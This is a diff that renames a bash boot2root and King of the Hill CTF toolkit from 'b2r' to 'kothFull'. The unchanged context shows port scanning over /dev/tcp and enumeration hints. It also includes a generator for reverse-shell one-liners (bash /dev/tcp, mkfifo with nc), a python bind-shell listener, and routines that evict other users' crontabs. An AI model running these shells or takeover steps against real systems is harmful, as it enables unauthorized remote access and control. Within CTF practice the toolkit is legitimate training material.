@@ -1,13 +1,13 @@
 #!/usr/bin/env bash
-# b2r — boot2root + King of the Hill toolkit
+# kothFull — boot2root + King of the Hill toolkit
 # Single-file bash. Zero deps beyond coreutils (+nmap/wordlists if present).
-# No AI, no external services — pure speed for CTF/KoTH/b2r boxes.
+# No AI, no external services — pure speed for CTF/KoTH/kothFull boxes.
 set -u
 VERSION="2.1.0"
-KING="${B2R_KING:-/root/king.txt}"
-NAME="${B2R_NAME:-}"
-STATE_DIR="${B2R_STATE:-/tmp/.b2r}"
-INTERVAL="${B2R_INTERVAL:-1}"
+KING="${KOTHFULL_KING:-/root/king.txt}"
+NAME="${KOTHFULL_NAME:-}"
+STATE_DIR="${KOTHFULL_STATE:-/tmp/.kothFull}"
+INTERVAL="${KOTHFULL_INTERVAL:-1}"
 
 die()  { printf '\033[31m[x]\033[0m %s\n' "$*" >&2; exit 1; }
 info() { printf '\033[32m[+]\033[0m %s\n' "$*"; }
@@ -20,7 +20,7 @@ declare -a FINDINGS=()
 findg() { FINDINGS+=("$1|$2"); }
 _banner() { timeout 4 bash -c "exec 3<>/dev/tcp/$1/$2; head -c 300 <&3" 2>/dev/null | head -2; }
 _tcp1()   { timeout 3 bash -c "exec 3<>/dev/tcp/$1/$2 && printf '%b' \"$3\" >&3 && head -c 500 <&3" 2>/dev/null; }
-need_name() { [ -n "$NAME" ] || die "name required: B2R_NAME=you b2r $CMD  or  b2r $CMD <name>"; }
+need_name() { [ -n "$NAME" ] || die "name required: KOTHFULL_NAME=you kothFull $CMD  or  kothFull $CMD <name>"; }
 is_root() { [ "$(id -u)" = 0 ]; }
 have()  { command -v "$1" >/dev/null 2>&1; }
 
@@ -33,7 +33,7 @@ cmd_scan() {
         -p|--ports) ports="$2"; shift 2;;
         full|quick) mode="$1"; shift;;
         *) t="$1"; shift;; esac; done
-    [ -n "$t" ] || die "usage: b2r scan <target> [quick|full] [-p ports]"
+    [ -n "$t" ] || die "usage: kothFull scan <target> [quick|full] [-p ports]"
     if [ -n "$ports" ]; then
         local open=""
         for p in ${ports//,/ }; do
@@ -50,7 +50,7 @@ cmd_scan() {
             is_root && nmap -sU --top-ports 50 -T4 --open -oN "$STATE_DIR/nmap-udp.txt" "$t" || warn "UDP scan needs root"
         else
             nmap $syn -T4 --top-ports 1000 --open -oN "$STATE_DIR/nmap.txt" "$t"
-            warn "run 'b2r scan $t full' on anything found, then 'b2r enum $t'"
+            warn "run 'kothFull scan $t full' on anything found, then 'kothFull enum $t'"
         fi
         return
     fi
@@ -61,14 +61,14 @@ cmd_scan() {
         (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && { echo "$p open"; open="$open $p"; } &
     done
     wait
-    [ -n "$open" ] && info "open:$open — run 'b2r enum $t'"
+    [ -n "$open" ] && info "open:$open — run 'kothFull enum $t'"
 }
 
 # ---------------------------------------------------------- enum
 # Per-service fingerprinting + "what to try first" hints.
 cmd_enum() {
     local t="${1:-}"
-    [ -n "$t" ] || die "usage: b2r enum <target>"
+    [ -n "$t" ] || die "usage: kothFull enum <target>"
     local open=""
 
     # gather open ports (reuse scan results or quick probe)
@@ -82,7 +82,7 @@ cmd_enum() {
             (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && open="$open $p"
         done
     fi
-    [ -z "$open" ] && die "nothing open on $t (try 'b2r scan $t full' — UDP?)"
+    [ -z "$open" ] && die "nothing open on $t (try 'kothFull scan $t full' — UDP?)"
     info "open ports:$open"
 
     for p in $open; do
@@ -99,7 +99,7 @@ cmd_enum() {
              hdr "$p/http"
              local proto=http; [ "$p" = 8443 ] && proto=https
              timeout 5 bash -c "printf 'HEAD / HTTP/1.0\r\n\r\n' >&3; cat <&3" 3<>"/dev/tcp/$t/$p" 2>/dev/null | head -6
-             warn "next: b2r web $proto://$t:$p/  ; check /robots.txt /sitemap.xml /server-status; nikto/dirsearch if installed";;
+             warn "next: kothFull web $proto://$t:$p/  ; check /robots.txt /sitemap.xml /server-status; nikto/dirsearch if installed";;
         88)  hdr "88/kerberos"; warn "kerbrute userenum; AS-REP roast: GetNPUsers.py";;
         111) hdr "111/rpcbind"; warn "showmount -e $t  → nfs mounts";;
         139|445) hdr "$p/smb"
@@ -129,7 +129,7 @@ cmd_enum() {
         esac
     done
     echo
-    info "enum done — deep-dive each service, or 'b2r creds' after first shell"
+    info "enum done — deep-dive each service, or 'kothFull creds' after first shell"
 }
 
 # ---------------------------------------------------------- web
@@ -139,7 +139,7 @@ cmd_web() {
     while [ $# -gt 0 ]; do case "$1" in
         -w|--wordlist) wl="$2"; shift 2;; *) url="$1"; shift;; esac; done
     url="${url%/}"
-    [ -n "$url" ] || die "usage: b2r web <url> [-w wordlist]"
+    [ -n "$url" ] || die "usage: kothFull web <url> [-w wordlist]"
     have curl || warn "no curl — results limited"
     hdr "headers"
     curl -ksI --max-time 8 "$url" 2>/dev/null | head -10
@@ -171,12 +171,12 @@ cmd_web() {
 # ---------------------------------------------------------- rev
 # Reverse shell cheat generator.
 cmd_rev() {
-    local lh="${1:-${B2R_LHOST:-}}"; local lp="${2:-4444}"
-    [ -n "$lh" ] || die "usage: b2r rev <lhost> [lport]  (or B2R_LHOST=ip)"
+    local lh="${1:-${KOTHFULL_LHOST:-}}"; local lp="${2:-4444}"
+    [ -n "$lh" ] || die "usage: kothFull rev <lhost> [lport]  (or KOTHFULL_LHOST=ip)"
     local tun
     tun=$(ip -4 addr show 2>/dev/null | awk '/inet /{print $2}' | cut -d/ -f1 | grep -v '^127\.' | head -1)
     [ "$lh" = "me" ] && lh="$tun"
-    hdr "reverse shells → $lh:$lp   (listener: b2r listen $lp)"
+    hdr "reverse shells → $lh:$lp   (listener: kothFull listen $lp)"
     cat <<EOF
 bash:    bash -i >& /dev/tcp/$lh/$lp 0>&1
 sh:      rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $lh $lp >/tmp/f
@@ -197,7 +197,7 @@ EOF
 # ---------------------------------------------------------- listen
 cmd_listen() {
     local lp="${1:-4444}"
-    info "listener on :$lp — after connect, upgrade tty: b2r tty"
+    info "listener on :$lp — after connect, upgrade tty: kothFull tty"
     if have rlwrap; then rlwrap nc -lvnp "$lp"
     elif have nc; then nc -lvnp "$lp"
     else python3 -c "import socket;s=socket.socket();s.bind(('', $lp));s.listen(1);c,_=s.accept();import os;os.dup2(c.fileno(),0);os.dup2(c.fileno(),1);os.dup2(c.fileno(),2);os.execvp('/bin/bash',['/bin/bash'])"; fi
@@ -249,7 +249,7 @@ cmd_auto() {
     local t="" mode="quick"
     while [ $# -gt 0 ]; do case "$1" in
         full|quick) mode="$1"; shift;; -v) VERBOSE=1; shift;; *) t="$1"; shift;; esac; done
-    [ -n "$t" ] || die "usage: b2r auto <target> [quick|full] [-v]"
+    [ -n "$t" ] || die "usage: kothFull auto <target> [quick|full] [-v]"
     mkdir -p "$STATE_DIR"; : > "$STATE_DIR/auto.txt"; OUT="$STATE_DIR/auto.txt"
     say "$(hdr "auto: $t ($mode)")"
 
@@ -262,9 +262,9 @@ cmd_auto() {
     else
         for p in 21 22 23 25 53 80 88 110 111 135 139 143 161 389 443 445 873 1080 1433 2049 2375 3306 3389 4369 5432 5900 5985 6379 8000 8080 8443 8888 9200 9418 11211 27017; do
             (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && echo "$p"
-        done > /tmp/.b2r-ports.$$; open=$(tr '\n' ' ' < /tmp/.b2r-ports.$$); rm -f /tmp/.b2r-ports.$$
+        done > /tmp/.kothFull-ports.$$; open=$(tr '\n' ' ' < /tmp/.kothFull-ports.$$); rm -f /tmp/.kothFull-ports.$$
     fi
-    [ -z "${open// /}" ] && die "no open ports on $t — try 'b2r auto $t full' or UDP"
+    [ -z "${open// /}" ] && die "no open ports on $t — try 'kothFull auto $t full' or UDP"
     say "open ports: $open"
 
     for p in $open; do
@@ -292,7 +292,7 @@ cmd_auto() {
                     c=$(curl -ks -o /dev/null -w '%{http_code}' --max-time 4 "$proto://$t:$p/$f" 2>/dev/null)
                     case "$c" in 200|301|302) say "  /$f -> $c"; [ "$f" = .git/HEAD ] && findg 0 "web:$p .git exposed — dump source"; [ "$f" = .env ] && findg 0 "web:$p .env exposed — creds";; esac
                 done
-                findg 1 "http:$p — 'b2r web $proto://$t:$p/' for full enum"
+                findg 1 "http:$p — 'kothFull web $proto://$t:$p/' for full enum"
             else
                 b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"; findg 1 "http?:$p"
             fi;;
@@ -363,7 +363,7 @@ cmd_auto() {
     for f in "${FINDINGS[@]}"; do sev="${f%%|*}"; txt="${f#*|}"
         [ "$sev" = 1 ] && { say "  $i. [med]  $txt"; i=$((i+1)); }; done
     say ""
-    say "report saved: $STATE_DIR/auto.txt — hit a [CRIT], then 'b2r privesc' + 'b2r creds' on the shell"
+    say "report saved: $STATE_DIR/auto.txt — hit a [CRIT], then 'kothFull privesc' + 'kothFull creds' on the shell"
 }
 
 # ============================================================ KOTH
@@ -376,7 +376,7 @@ cmd_grabd() {
     need_name; is_root || warn "not root — writes to $KING may fail"
     mkdir -p "$STATE_DIR"
     [ -f "$STATE_DIR/grab.pid" ] && kill -0 "$(cat "$STATE_DIR/grab.pid")" 2>/dev/null && die "already running"
-    B2R_NAME="$NAME" B2R_KING="$KING" B2R_INTERVAL="$INTERVAL" setsid nohup "$0" grab >/dev/null 2>&1 &
+    KOTHFULL_NAME="$NAME" KOTHFULL_KING="$KING" KOTHFULL_INTERVAL="$INTERVAL" setsid nohup "$0" grab >/dev/null 2>&1 &
     echo $! > "$STATE_DIR/grab.pid"; info "crown loop detached (pid $!)"
 }
 cmd_stop() {
@@ -432,7 +432,7 @@ cmd_harden() {
         [ -f "$c" ] || continue; u="${c##*/}"; { [ "$u" = root ] || [ "$u" = "$me" ]; } && continue
         mv "$c" "$STATE_DIR/evicted/cron-$u" 2>/dev/null && info "evicted crontab: $u"
     done
-    info "done — 'b2r grabd $NAME' then 'b2r parryd $NAME'"
+    info "done — 'kothFull grabd $NAME' then 'kothFull parryd $NAME'"
 }
 cmd_unim() { chattr -i "$KING" 2>/dev/null && info "mutable again" || warn "nothing"; }
 cmd_parry() {
@@ -466,7 +466,7 @@ cmd_parry() {
 cmd_parryd() {
     need_name; mkdir -p "$STATE_DIR"
     find / -xdev -perm -4000 -type f 2>/dev/null | sort > "$STATE_DIR/suid-baseline"
-    B2R_NAME="$NAME" B2R_KING="$KING" B2R_INTERVAL="$INTERVAL" setsid nohup "$0" parry >"$STATE_DIR/parry.log" 2>&1 &
+    KOTHFULL_NAME="$NAME" KOTHFULL_KING="$KING" KOTHFULL_INTERVAL="$INTERVAL" setsid nohup "$0" parry >"$STATE_DIR/parry.log" 2>&1 &
     echo $! > "$STATE_DIR/parry.pid"; info "parry detached (pid $!)"
 }
 cmd_status() {
@@ -475,10 +475,10 @@ cmd_status() {
     echo "parry: $([ -f "$STATE_DIR/parry.pid" ] && kill -0 "$(cat "$STATE_DIR/parry.pid" 2>/dev/null)" 2>/dev/null && echo running || echo stopped)"
     echo "who:   $(who 2>/dev/null | awk '{print $1}' | sort -u | tr '\n' ' ')"
 }
-cmd_install() { cp "$0" /usr/local/bin/b2r && chmod +x /usr/local/bin/b2r && info "installed /usr/local/bin/b2r" || die "need root"; }
+cmd_install() { cp "$0" /usr/local/bin/kothFull && chmod +x /usr/local/bin/kothFull && info "installed /usr/local/bin/kothFull" || die "need root"; }
 
 usage() { cat <<EOF
-b2r v$VERSION — boot2root + King of the Hill toolkit (no AI, no deps)
+kothFull v$VERSION — boot2root + King of the Hill toolkit (no AI, no deps)
 
 ONE-SHOT:
   auto <target> [full] [-v] FULL PIPELINE — scan, fingerprint, auto-test
@@ -504,10 +504,10 @@ KOTH (crown):
   parry <name>              anti-backdoor watch (auto-revert persistence)
   parryd <name>             same, detached
   status / stop / unim      crown state / stop loops / chattr -i
-  install                   → /usr/local/bin/b2r
+  install                   → /usr/local/bin/kothFull
 
-env: B2R_NAME B2R_KING B2R_INTERVAL B2R_LHOST
-b2r flow:  scan → enum → web → rev → listen → privesc → creds → root
+env: KOTHFULL_NAME KOTHFULL_KING KOTHFULL_INTERVAL KOTHFULL_LHOST
+kothFull flow:  scan → enum → web → rev → listen → privesc → creds → root
 koth flow: recon → root → harden you → grabd you → parryd you
 EOF
 }
@@ -524,5 +524,5 @@ case "$CMD" in
     status) cmd_status;;    stop) cmd_stop;;        unim) cmd_unim;;
     install) cmd_install;;
     ""|-h|--help|help) usage;;
-    *) die "unknown '$CMD' — b2r help";;
+    *) die "unknown '$CMD' — kothFull help";;
 esac
